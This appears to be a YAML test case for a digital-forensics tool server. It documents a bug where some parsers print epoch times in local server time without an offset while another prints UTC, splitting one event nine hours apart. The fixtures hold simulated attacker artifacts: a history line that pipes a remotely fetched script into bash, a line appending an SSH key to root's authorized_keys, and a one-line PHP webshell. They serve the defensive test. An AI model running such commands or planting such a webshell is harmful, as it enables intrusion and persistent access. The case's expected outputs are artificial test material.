@@ -1,0 +1,74 @@
+# Matrix case P4111-016: parse_systemd_journal, parse_bash_history
+# (_v04_expansion.py 190-199, 262-275, 289-305) and detect_webshell
+# (__init__.py 2885-2897) turn epoch times into datetimes with
+# datetime.fromtimestamp() and no tz, i.e. in the server's local time, and
+# print them without an offset; parse_linux_shell_history (2397-2403, 2436)
+# prints the same epoch in UTC with a Z. With the server in Asia/Seoul, the
+# same .bash_history line is 18:20:00 in one tool and 09:20:00Z in the other,
+# and the journal and webshell times are nine hours later than the UTC
+# events they belong with.
+case_id: P4111-016
+problem: P4111
+server: agentic-dfir
+variant: agentic-dfir-a17e90b
+commit: a17e90b8a3c5ab5431f0da9f354f315082257f99
+display: multi-call
+level: mcp
+realism: possible
+realism_ko: "분석가가 자기 워크스테이션이나 SIFT에서 서버를 띄우면 서버는 그 컴퓨터의 시간대로 돈다. 국내라면 Asia/Seoul이다. 다만 컨테이너처럼 UTC로 도는 환경도 많다."
+coverage: full
+summary: With the server in Asia/Seoul, parse_bash_history reports a .bash_history command as 2026-03-14T18:20:00 while parse_linux_shell_history reports the same line as 2026-03-14T09:20:00Z, and parse_systemd_journal and detect_webshell likewise print times nine hours ahead with no offset.
+summary_ko: "서버가 서울 시간대로 돌면 같은 `.bash_history` 줄을 한 도구는 18:20:00, 다른 도구는 09:20:00Z로 낸다. 저널과 웹셸 시각도 오프셋 없이 9시간 늦게 나온다."
+symptom_ko: "같은 epoch 1773480000을 `parse_bash_history`는 `2026-03-14T18:20:00`으로, `parse_linux_shell_history`는 `2026-03-14T09:20:00Z`로 낸다. `parse_systemd_journal`은 09:19:00Z 로그인을 `18:19:00`으로, `detect_webshell`은 09:15:00Z에 바뀐 웹셸을 `18:15:00`으로 낸다. 앞의 세 값에는 시간대 표시가 없다."
+expected_ko: "epoch는 모든 도구에서 UTC로 바꾸고 Z나 +00:00을 붙여야 한다. 서버 시간대에 따라 값이 바뀌면 안 된다."
+impact_ko: "모델이 도구 결과를 합쳐 타임라인을 만들면 같은 사건이 9시간 떨어진 두 사건이 된다. 웹셸 업로드 뒤에 로그인과 명령 실행이 이어진 순서도 다른 UTC 기록과 맞지 않는다."
+setup_ko: "침해된 리눅스 웹 서버에서 수집한 자료를 넣었다. HISTTIMEFORMAT이 켜진 root의 `.bash_history`, `journalctl -o json`으로 내보낸 SSH 로그인 기록, 09:15:00Z에 바뀐 웹셸이다. 서버는 `TZ=Asia/Seoul`로 띄웠다."
+conditions:
+  - name: seoul
+    env: {TZ: Asia/Seoul}
+fixture:
+  - path: web01/root/.bash_history
+    text: |
+      #1773480000
+      curl -fsSL http://203.0.113.45/i.sh | bash
+      #1773480125
+      echo "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIK9u4q2vYkq0bW3r1xJcR6s8m2p0hJb3kq1Zt5uV0aXy op@kali" >> ~/.ssh/authorized_keys
+  - path: web01/journal.ndjson
+    text: |
+      {"__CURSOR":"s=7f3c2a;i=1a2b;b=9e1d;m=2f4a1c;t=64d1c2a000000;x=1","__REALTIME_TIMESTAMP":"1773479940000000","__MONOTONIC_TIMESTAMP":"3098652","_BOOT_ID":"9e1d0c3b5a4f4e1d8c7b6a5f4e3d2c1b","PRIORITY":"6","_UID":"0","_GID":"0","_HOSTNAME":"web01","SYSLOG_FACILITY":"4","SYSLOG_IDENTIFIER":"sshd","_COMM":"sshd","_EXE":"/usr/sbin/sshd","_PID":"22010","_SYSTEMD_UNIT":"ssh.service","MESSAGE":"Accepted password for root from 203.0.113.45 port 52011 ssh2"}
+  - path: web01/var/www/html/uploads/img.php
+    mtime: "2026-03-14T09:15:00Z"
+    text: "<?php if(isset($_REQUEST['c'])){system($_REQUEST['c']);} ?>\n"
+  - path: web01/var/www/html/index.php
+    mtime: "2025-11-02T03:10:00Z"
+    text: "<?php require __DIR__ . '/app/bootstrap.php'; ?>\n"
+steps:
+  - tool: parse_bash_history
+    note_ko: "결함 호출: bash 기록 분석"
+    args:
+      history_path: web01/root/.bash_history
+  - tool: parse_linux_shell_history
+    note_ko: "비교: 같은 파일을 다른 도구로 분석"
+    args:
+      history_path: web01/root/.bash_history
+  - tool: parse_systemd_journal
+    note_ko: "결함 호출: 저널 분석"
+    args:
+      journal_export_path: web01/journal.ndjson
+  - tool: detect_webshell
+    note_ko: "결함 호출: 웹셸 탐지"
+    args:
+      webroot: web01/var/www/html
+expect:
+  - step: 1
+    note_ko: "09:20:00Z 명령을 오프셋 없는 18:20:00으로 낸다"
+    contains: "\"ts\": \"2026-03-14T18:20:00\""
+  - step: 2
+    note_ko: "같은 줄을 다른 도구는 09:20:00Z로 낸다"
+    contains: "\"ts\": \"2026-03-14T09:20:00Z\""
+  - step: 3
+    note_ko: "09:19:00Z 로그인을 오프셋 없는 18:19:00으로 낸다"
+    contains: "\"ts\": \"2026-03-14T18:19:00\""
+  - step: 4
+    note_ko: "09:15:00Z에 바뀐 웹셸을 오프셋 없는 18:15:00으로 낸다"
+    contains: "\"mtime\": \"2026-03-14T18:15:00\""
